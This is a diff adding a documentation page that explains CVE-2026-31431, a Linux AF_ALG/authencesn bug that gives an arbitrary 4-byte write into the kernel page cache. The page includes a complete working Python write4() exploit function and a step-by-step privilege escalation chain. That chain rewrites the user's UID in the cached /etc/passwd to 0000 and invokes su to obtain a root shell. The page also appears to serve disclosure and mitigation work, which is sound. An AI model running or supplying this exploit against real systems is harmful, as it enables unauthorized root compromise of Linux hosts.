@@ -1,0 +1,140 @@
+---
+title: "How CVE-2026-31431's write4 page-cache primitive works"
+description: "Technical deep dive into how CVE-2026-31431 abuses the algif_aead AF_ALG splice path to achieve an arbitrary 4-byte page-cache write on Linux."
+---
+
+The core primitive in CVE-2026-31431 ("Copy Fail") is a 4-byte arbitrary write into any readable file's kernel page-cache. It works by exploiting the in-place AEAD execution path in the Linux AF_ALG socket interface — the kernel's userspace-facing crypto API. No file is written to disk; only the in-memory page-cache copy is modified, which is enough to hijack subsequent reads by libc and PAM.
+
+## The AF_ALG socket interface
+
+AF_ALG is a socket family that exposes the Linux kernel's crypto subsystem to userspace. You create a **master socket** bound to an algorithm, configure it with a key, then call `accept()` to get an **op socket** for individual operations. Per-operation parameters (IV, operation direction, associated data length) travel as control messages on `sendmsg`, not as socket options.
+
+The constants used by the exploit map directly to kernel headers:
+
+```python
+AF_ALG                    = 38
+SOL_ALG                   = 279
+ALG_SET_KEY               = 1
+ALG_SET_IV                = 2
+ALG_SET_OP                = 3
+ALG_SET_AEAD_ASSOCLEN     = 4
+ALG_OP_DECRYPT            = 0
+ALG_NAME                  = "authencesn(hmac(sha256),cbc(aes))"
+```
+
+The `authencesn` algorithm is an authenticated-encryption scheme that prepends an 8-byte AAD header consisting of a 4-byte SPI followed by a 4-byte sequence number (`seqno_lo`). That `seqno_lo` field is what the exploit uses as the write vector.
+
+## The in-place AEAD bug
+
+`algif_aead` runs AEAD operations in-place: `req->src == req->dst`. When you feed source data into the op socket via `splice()` from a regular file, the kernel builds source and destination scatterlists that both point at the same page-cache pages from that file.
+
+The `authencesn` algorithm has a scratch-write step: before authentication, it copies the AAD's `seqno_lo` field (bytes 4–7 of the 8-byte AAD) into the destination buffer at offset `assoclen + cryptlen`. Because the destination scatterlist points directly at the spliced page-cache page, that write lands in the page-cache — not in a private kernel buffer. The on-disk file is never touched; only the cached copy in RAM is modified.
+
+## The write4() function
+
+```python
+def write4(target_path: str, file_offset: int, four_bytes: bytes) -> None:
+    """Overwrite 4 bytes of target_path's page cache at file_offset."""
+    if len(four_bytes) != 4:
+        raise ValueError("write4 takes exactly 4 bytes")
+
+    fd_target = os.open(target_path, os.O_RDONLY)
+    try:
+        os.read(fd_target, 4096)  # populate page cache
+        master = socket.socket(AF_ALG, socket.SOCK_SEQPACKET, 0)
+        master.bind(("aead", ALG_NAME))
+        master.setsockopt(SOL_ALG, ALG_SET_KEY,
+                          authenc_keyblob(b"\x00" * 32, b"\x00" * 16))
+        op, _ = master.accept()
+        try:
+            aad = b"\x00" * 4 + four_bytes  # SPI || seqno_lo
+            cmsg = [
+                (SOL_ALG, ALG_SET_OP,            struct.pack("I", ALG_OP_DECRYPT)),
+                (SOL_ALG, ALG_SET_IV,            struct.pack("I", 16) + b"\x00" * 16),
+                (SOL_ALG, ALG_SET_AEAD_ASSOCLEN, struct.pack("I", 8)),
+            ]
+            op.sendmsg([aad], cmsg, socket.MSG_MORE)
+
+            pr, pw = os.pipe()
+            try:
+                n = os.splice(fd_target, pw, 32, offset_src=file_offset)
+                n = os.splice(pr, op.fileno(), n)
+            finally:
+                os.close(pr); os.close(pw)
+
+            try:
+                op.recv(64)
+            except OSError as e:
+                if e.errno not in (errno.EBADMSG, errno.EINVAL):
+                    raise
+        finally:
+            op.close(); master.close()
+    finally:
+        os.close(fd_target)
+```
+
+Each step serves a specific role:
+
+1. **Populate page cache** — `os.read(fd_target, 4096)` forces the kernel to load the target page into the page-cache before the splice. If the page is not cached, `splice()` may pull from disk into a fresh page; this read ensures we are working with a stable, cached copy.
+2. **Create master socket** — `socket.socket(AF_ALG, socket.SOCK_SEQPACKET, 0)` opens the AF_ALG socket family.
+3. **Bind + set key** — `bind(("aead", ALG_NAME))` selects `authencesn(hmac(sha256),cbc(aes))`. The key is all-zeros; its value does not affect the scratch-write path.
+4. **Accept op socket** — `master.accept()` returns the per-operation socket used for data transfer.
+5. **Build AAD with target bytes at seqno_lo** — `aad = b"\x00" * 4 + four_bytes` places the 4 bytes you want to write into positions 4–7. These become `seqno_lo`, the field `authencesn` will scratch-write into the destination.
+6. **sendmsg with MSG_MORE** — sends the AAD and control messages (operation type, IV, assoclen). `MSG_MORE` signals that the ciphertext payload will follow in a subsequent call.
+7. **splice file→pipe→op socket** — feeds 32 bytes of the target file's page-cache into the op socket via an intermediate pipe. The `offset_src=file_offset` argument controls which 4096-byte page is targeted.
+8. **recv (EBADMSG expected)** — triggers the decryption. Auth verification fails (the ciphertext and tag are zeroes), so the kernel returns `EBADMSG`. But the scratch-write of `seqno_lo` into the destination scatterlist has already fired. The exploit catches `EBADMSG` and `EINVAL` explicitly.
+
+## The splice path in detail
+
+The two-step splice is the mechanism that places page-cache pages into the writable destination scatterlist:
+
+1. `os.splice(fd_target, pw, 32, offset_src=file_offset)` — moves 32 bytes from the target file's page-cache into the write end of a pipe. The `offset_src` parameter controls the starting byte offset within the file from which data is read; the kernel maps the underlying page-cache page directly into the pipe without copying.
+2. `os.splice(pr, op.fileno(), n)` — moves those same bytes from the read end of the pipe into the AF_ALG op socket.
+
+Because `algif_aead` runs in-place (`req->dst = req->src`), the source scatterlist built from the pipe's pages and the destination scatterlist point at the **same** page-cache pages. When `authencesn` writes `seqno_lo` to `dst[assoclen + cryptlen]` — that is, at byte offset `8 + 16 = 24` from the start of the spliced region — it writes directly into the file's cached page. The absolute file offset of the 4-byte write is therefore `file_offset + 24`.
+
+<Note>
+The pipe acts as a zero-copy bridge. The kernel does not copy the bytes into a new buffer — it maps the same physical page-cache page into both the source and destination scatterlists.
+</Note>
+
+## Why EBADMSG is expected
+
+When you call `op.recv(64)`, it triggers the actual AEAD decryption. `authencesn` verifies the HMAC-SHA256 authentication tag. Because we sent zero bytes as ciphertext and a zeroed tag rather than a genuine ciphertext encrypted under the all-zero key, tag verification fails and the kernel returns `EBADMSG` (or `EINVAL` on some kernel versions).
+
+This is not a failure. The scratch-write of `seqno_lo` into the destination scatterlist fires during the **decryption phase**, before the authentication check completes. By the time `EBADMSG` propagates back to userspace, the 4-byte write has already landed in the page-cache page.
+
+<Warning>
+On a vulnerable kernel, catching `EBADMSG` here does **not** mean the write failed — it confirms the operation reached the point where the scratch-write fires. Check the page-cache contents directly to confirm the write landed.
+</Warning>
+
+## The LPE chain
+
+The `write4` primitive becomes a local privilege escalation through a targeted attack on `/etc/passwd`:
+
+<Steps>
+  <Step title="Locate the UID field">
+    `find_uid_field()` reads `/etc/passwd` as bytes and walks it line by line to find the entry for the running user. It returns the byte offset of the 4-character UID field (e.g., `1000`) and the current UID string. The technique requires a 4-digit UID (1000–9999) so the replacement fits exactly.
+  </Step>
+  <Step title="Overwrite the UID in page cache">
+    `write4(PASSWD, uid_off, b"0000")` splices from `/etc/passwd` at the exact offset of the UID field and places `b"0000"` in `seqno_lo`. The scratch-write overwrites those 4 bytes in the kernel's page-cache copy of `/etc/passwd`. The on-disk file is unchanged.
+  </Step>
+  <Step title="Verify the write landed">
+    The exploit immediately reads back the same byte range from `/etc/passwd`. Because the page is cached, this read hits the corrupted page-cache copy and returns `b"0000"`. A call to `getpwnam(user)` (which goes through libc's NSS layer, also reading the page-cache) now reports `pw_uid = 0`.
+  </Step>
+  <Step title="Invoke su to escalate">
+    Running `su <user>` prompts for the user's real password. PAM validates it against `/etc/shadow`, which is untouched. Because `getpwnam(user).pw_uid` now returns `0`, PAM calls `setuid(0)` and drops the user into a root shell.
+  </Step>
+</Steps>
+
+<Tip>
+The page-cache corruption persists until the page is evicted. To clean up after testing, run `echo 3 > /proc/sys/vm/drop_caches` from the root shell you just obtained, or reboot. You can also call `posix_fadvise(fd, 0, 0, POSIX_FADV_DONTNEED)` from a non-privileged user on any file they can read.
+</Tip>
+
+<CardGroup cols={2}>
+  <Card title="Affected systems" icon="server" href="/affected-systems">
+    Which kernel versions and distributions are vulnerable, and what prerequisites the exploit requires.
+  </Card>
+  <Card title="Mitigation" icon="shield-check" href="/mitigation">
+    How to patch, block the attack surface, or detect exploitation attempts.
+  </Card>
+</CardGroup>
